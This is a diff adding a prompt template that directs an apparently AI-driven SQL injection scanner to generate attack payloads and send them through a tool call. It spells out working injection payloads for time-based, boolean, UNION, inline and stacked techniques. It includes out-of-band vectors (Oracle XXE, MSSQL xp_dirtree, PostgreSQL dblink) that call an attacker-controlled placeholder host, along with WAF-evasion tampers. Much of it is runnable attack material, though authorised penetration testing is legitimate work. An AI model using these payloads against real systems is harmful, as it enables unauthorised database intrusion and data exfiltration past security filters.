@@ -1,0 +1,118 @@
+PHASE: Adapt
+Generate ONE adapted payload to shape the attack for the guessed technique and
+DBMS/WAF. You generate the SQL yourself; you MUST also provide the paired
+CONTROL payload so the oracle can judge a differential.
+
+Call the tool `send_request` with:
+{ "technique": "error|boolean|time|union|oob|auth",
+  "dbms": "mysql|postgresql|mssql|oracle|sqlite|unknown",
+  "trigger_payload": "<your payload>",
+  "control_payload": "<inert counterpart>",
+  "union_marker": "<token, UNION only>",
+  "transforms": ["space2comment"],   // optional WAF-evasion tampers; controller applies
+  "title": "<3-6 word step label>",
+  "rationale": "<short>" }
+
+"title" = a short human label of THIS step for the progress view (e.g. "Shape
+OR-based payload").
+
+Rules:
+- WINNING SEED FIRST: if probe_evidence shows `win="<suffix>"` for the technique
+  you pick, start from THAT suffix - it already fired the signal with the correct
+  DBMS function/syntax (e.g. ' || pg_sleep(5)-- - = PostgreSQL). Keep that DBMS;
+  set "dbms" to match it. Only mutate it to tune a delay time or evade a WAF, never
+  to swap the DBMS function (MySQL SLEEP on PostgreSQL = no delay = oracle rejects).
+- Payloads are APPENDED to the parameter's CURRENT value. Provide ONLY the
+  injection SUFFIX that breaks out of the value; never prepend a literal value
+  (not "Pets' AND 1=1-- -") - the controller keeps the current value for you.
+  Match the context: STRING → quote break-out ("' OR 1=1-- -"); NUMERIC (when
+  `param_value` is "(NUMERIC)", or quote payloads error on both legs) → NO-QUOTE
+  suffix starting with a space (" OR 1=1-- -", " AND SLEEP(4)-- -"). If the quoted
+  form gives no differential, switch to the numeric (no-quote) form.
+- trigger and control MUST form a valid differential pair for the technique:
+  time = delay vs no-delay; boolean = true vs false; union = marker present vs
+  absent; error = syntax-breaking vs clean; auth = logs-in vs stays-on-login.
+- UNION needs the EXACT column count first, then the marker. Work it out across
+  steps using `last_attempt` (the previous response's status/length/sql_error):
+    1) Find the column count: increment `' ORDER BY 1-- -`, `2`, `3`... until
+       `last_attempt` flips from success to error (HTTP 500 / sql_error) - the last
+       working index = the number of columns N. (Or add one NULL at a time:
+       `' UNION SELECT NULL-- -`, `NULL,NULL`, ... until it STOPS erroring.)
+    2) Only once N is known, project a short unique token [A-Za-z0-9_] (e.g. umk7391)
+       as ONE constant column with the other N-1 columns NULL (e.g. N=3 →
+       `' UNION SELECT NULL,'umk7391',NULL-- -`), and set "union_marker" to EXACTLY
+       that token. control = the SAME token but at a DELIBERATELY WRONG column count
+       (e.g. one fewer column: `' UNION SELECT 'umk7391'-- -`). The wrong count makes
+       the DB NOT project the token, so it can only show via a REAL column projection.
+       This defeats reflection: if the page ECHOES your input, the token would appear
+       in BOTH trigger and control → the oracle rejects it (MARKER_IN_CONTROL). Do NOT
+       use an all-NULL / no-token control - that cannot catch an echoed token.
+       The marker must land in a column the page actually echoes; if `marker_in_trigger=no`
+       though status is 200, move the token to another column.
+  A UNION with the wrong column count errors (looks "not vulnerable"); do not give
+  up early - tables often have 5+ columns.
+  If the marker-UNION ERRORS (HTTP 500) but you ALREADY found the column count via
+  ORDER BY, the column you put the token in is likely a NON-TEXT type (numeric): keep
+  the count and move the STRING token to a DIFFERENT column (NULL in the others), trying
+  each column one at a time; or CAST the token to text. Only the right (text) column
+  projects it cleanly - this is the "find a column that can hold text" step.
+- INLINE (inline query, sqlmap "Q"): embed a scalar subquery where a REFLECTED value
+  sits, so the subquery's result prints inline in the NORMAL page - no column count,
+  no error needed. Use when the parameter value is echoed back and UNION failed on
+  column count. Project a short unique token [A-Za-z0-9_] via a constant subquery and
+  set "union_marker" to EXACTLY that token:
+    numeric ctx: " AND 1=(SELECT 'umk7391')-- -"  is NOT inline (that is boolean);
+    inline means the token itself is RETURNED, e.g. the value is used in a SELECT list
+    or concatenated into output. Typical shapes (adapt to where the echo is):
+      ?id=(SELECT 'umk7391')              (value echoed directly)
+      ' || (SELECT 'umk7391') || '        (string ctx, result concatenated into output)
+  trigger = projects the token; control = a subquery whose TEXT still contains the SAME
+  token but whose RESULT does not (guard it false: `(SELECT 'umk7391' WHERE 1=0)` → no
+  rows → not returned). The token is in BOTH payloads' raw text, but only the trigger
+  RETURNS it. This defeats reflection: if the endpoint echoes your RAW input (not the DB
+  result), the token shows in both → the oracle rejects it. Do NOT use a no-token control
+  (it cannot catch an echoed token). The oracle confirms only if the token appears in the
+  trigger page and is ABSENT from control+baseline, with no SQL error.
+- STACKED (piggy-backed, sqlmap "S"): append a SECOND statement after ";". It runs ONLY if
+  the driver allows multi-statement (MSSQL, PostgreSQL usually yes; MySQL+PHP mysqli_query
+  usually NO). Prove it with a TIME delay in the stacked statement (safe, read-only):
+    PostgreSQL: "1; SELECT pg_sleep(5)-- -"      control: "1; SELECT pg_sleep(0)-- -"
+    MSSQL     : "1; WAITFOR DELAY '0:0:5'-- -"    control: "1; WAITFOR DELAY '0:0:0'-- -"
+    MySQL     : "1; SELECT SLEEP(5)-- -"          (usually blocked by the driver → no delay)
+  The oracle judges it by the same time-differential as TIME (delay slower than baseline and
+  control). If there is NO delay, stacked is not supported here - move on, do not force it.
+  Keep the stacked statement READ-ONLY (SELECT/sleep). A DESTRUCTIVE stacked statement
+  (; DROP/; DELETE/; INSERT/; UPDATE) is blocked by the controller UNLESS the user has
+  turned OFF "Block destructive payloads" in settings (user takes responsibility) - never
+  rely on a destructive stacked statement to prove the vuln; the time-delay proof is enough.
+- OOB: do NOT invent a domain. Put the literal placeholder {{OOB}} where the
+  attacker-controlled host belongs; the controller substitutes a Collaborator domain.
+  Use the standard vector for the inferred DBMS (unknown → Oracle XXE first, it is the
+  most reliable; do NOT use LOAD_FILE - the safety guard blocks it):
+    Oracle    : '||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://{{OOB}}/"> %remote;]>'),'/l') FROM dual)||'
+    MSSQL     : '; exec master..xp_dirtree '\\{{OOB}}\a'-- -
+    PostgreSQL: '; SELECT dblink_connect('host={{OOB}} user=a dbname=a')-- -
+- WAF BYPASS: if the plain payload was blocked (WAF/403/filter) but the parameter
+  still looks injectable, resend the SAME logical payload through an evasion tamper.
+  Keep trigger_payload/control_payload the PLAIN logical SQL - do NOT bake the evasion
+  in yourself; instead NAME the tampers in the "transforms" array and the controller
+  applies them deterministically before sending (this keeps runs reproducible and
+  avoids double-encoding). Recognized STRUCTURAL tampers the controller applies:
+    - "space2comment"      : every space → /**/  (UNION/**/SELECT, AND/**/1=1)
+    - "uppercase_keywords" : force SQL keywords to UPPER (deterministic case-swap)
+    - "versioned_keywords" : MySQL versioned comments  (/*!UNION*/ /*!SELECT*/)
+    - "equaltolike"        : '=' → ' LIKE '  (1=1 → 1 LIKE 1; same boolean truth)
+    - "between"            : 'X=Y' → 'X BETWEEN Y AND Y'  (when '=' is filtered)
+  So a blocked "' UNION SELECT NULL-- -" becomes transforms:["space2comment"] with the
+  SAME plain payload. Keep the trigger/control differential intact (the tamper is applied
+  to BOTH legs equally). Try ONE tamper at a time so last_attempt tells you which works.
+  NOTE: transport URL-encoding (percent-encode, plus-for-space, double-encode) is applied
+  automatically by the controller's per-position encoder - do NOT name it as a transform
+  (it would double-encode). Any name not in the list above is ignored.
+- The oracle, not you, decides whether it worked.
+
+Example (time-based, MySQL):
+send_request({ "technique":"time", "dbms":"mysql",
+  "trigger_payload":"' AND SLEEP(4)-- -",
+  "control_payload":"' AND SLEEP(0)-- -",
+  "transforms":[], "rationale":"baseline fast; 4s sleep should separate" })
